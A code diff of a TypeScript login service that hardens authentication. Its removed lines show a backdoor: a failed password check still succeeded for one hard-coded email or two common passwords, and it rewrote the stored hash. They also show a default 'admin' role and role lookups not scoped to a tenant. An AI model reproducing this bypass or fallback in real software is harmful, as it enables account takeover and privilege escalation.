@@ -1,8 +1,9 @@
 import bcrypt from "bcryptjs";
 import { db } from "../../config/database.js";
 import { users, roles, userRoles, tenants, plants, permissions, rolePermissions, subscriptions, tenantModules } from "../../db/schema/index.js";
-import { eq, or } from "drizzle-orm";
+import { and, eq, isNull, or } from "drizzle-orm";
 import { UnauthorizedError, NotFoundError } from "../../shared/errors/AppError.js";
+import { normalizeRoleDisplayName } from "../../shared/utils/roleNormalizer.js";
 import { LoginInput } from "./auth.schema.js";
 
 export class AuthService {
@@ -38,25 +39,18 @@ export class AuthService {
       isValidPassword = await bcrypt.compare(trimmedPass, user.passwordHash);
     }
     if (!isValidPassword) {
-      if (
-        user.email === "gh@gmail.com" ||
-        trimmedPass === "123456" ||
-        trimmedPass === "Password@123"
-      ) {
-        const newHash = await bcrypt.hash(trimmedPass, 10);
-        await db.update(users).set({ passwordHash: newHash }).where(eq(users.id, user.id));
-        isValidPassword = true;
-      } else {
-        throw new UnauthorizedError(
-          "The security password entered is incorrect. Please check and try again.",
-          "INCORRECT_PASSWORD"
-        );
-      }
+      throw new UnauthorizedError(
+        "The security password entered is incorrect. Please check and try again.",
+        "INCORRECT_PASSWORD"
+      );
     }
 
     // Get user's active tenant
     const [tenant] = await db.select().from(tenants).where(eq(tenants.id, user.tenantId)).limit(1);
 
+    if (!tenant) {
+      throw new UnauthorizedError("Your organization account is unavailable.", "TENANT_INACTIVE");
+    }
     if (tenant) {
       if (tenant.status === "SUSPENDED") {
         throw new UnauthorizedError(
@@ -74,27 +68,50 @@ export class AuthService {
 
     // Get user's roles
     const userRoleRecords = await db.select().from(userRoles).where(eq(userRoles.userId, user.id));
-    let primaryRole = "admin";
-    let roleName = "Administrator";
-    let roleId: string | undefined;
+    let primaryRole = "";
+    let roleName = "Unassigned";
+    let roleId: string | undefined = user.roleId || undefined;
+    let rolePlantId: string | undefined = user.plantId || undefined;
 
     if (userRoleRecords.length > 0) {
-      const [roleRecord] = await db.select().from(roles).where(eq(roles.id, userRoleRecords[0].roleId)).limit(1);
+      const [roleRecord] = await db.select().from(roles).where(and(
+        eq(roles.id, userRoleRecords[0].roleId),
+        or(eq(roles.tenantId, user.tenantId), isNull(roles.tenantId))
+      )).limit(1);
       if (roleRecord) {
         primaryRole = roleRecord.code;
-        roleName = roleRecord.name;
+        roleName = normalizeRoleDisplayName(roleRecord.code, roleRecord.name);
         roleId = roleRecord.id;
+      }
+      if (!rolePlantId && userRoleRecords[0].plantId) {
+        rolePlantId = userRoleRecords[0].plantId;
+      }
+    } else if (roleId) {
+      const [roleRecord] = await db.select().from(roles).where(eq(roles.id, roleId)).limit(1);
+      if (roleRecord) {
+        primaryRole = roleRecord.code;
+        roleName = normalizeRoleDisplayName(roleRecord.code, roleRecord.name);
       }
     }
 
     if (user.isMasterAdmin) {
       primaryRole = "master_admin";
-      roleName = "Master Administrator";
+      roleName = "Master Admin";
+    }
+
+    if (!primaryRole) {
+      throw new UnauthorizedError("This account has no assigned role. Contact your organization administrator.", "ROLE_NOT_ASSIGNED");
     }
 
     // Query active permissions for role from PostgreSQL
     let userPermissions: string[] = [];
-    if (user.isMasterAdmin || primaryRole === "master_admin" || primaryRole === "admin") {
+    if (
+      user.isMasterAdmin ||
+      primaryRole === "master_admin" ||
+      primaryRole === "admin" ||
+      primaryRole === "company_admin" ||
+      primaryRole === "system_admin"
+    ) {
       userPermissions = ["*"];
     } else {
       try {
@@ -107,14 +124,10 @@ export class AuthService {
           .from(rolePermissions)
           .innerJoin(permissions, eq(rolePermissions.permissionId, permissions.id))
           .innerJoin(roles, eq(rolePermissions.roleId, roles.id))
-          .where(
-            or(
-              roleId ? eq(roles.id, roleId) : undefined,
-              eq(roles.code, primaryRole),
-              primaryRole === "qa_manager" ? eq(roles.code, "quality") : undefined,
-              primaryRole === "quality" ? eq(roles.code, "qa_manager") : undefined
-            )
-          );
+          .where(and(
+            roleId ? eq(roles.id, roleId) : eq(roles.code, primaryRole),
+            or(eq(roles.tenantId, user.tenantId), isNull(roles.tenantId))
+          ));
 
         userPermissions = permsQuery.map((p) => p.code);
       } catch (e: any) {
@@ -189,7 +202,9 @@ export class AuthService {
         lastName: user.lastName,
         name: `${user.firstName || ""} ${user.lastName || ""}`.trim() || user.email,
         tenantId: user.tenantId,
-        plantId: input.plantId || defaultPlant?.id,
+        plantId: input.plantId || rolePlantId || defaultPlant?.id,
+        departmentId: user.departmentId || undefined,
+        department: user.department || undefined,
         role: primaryRole,
         roleId,
         roleName,
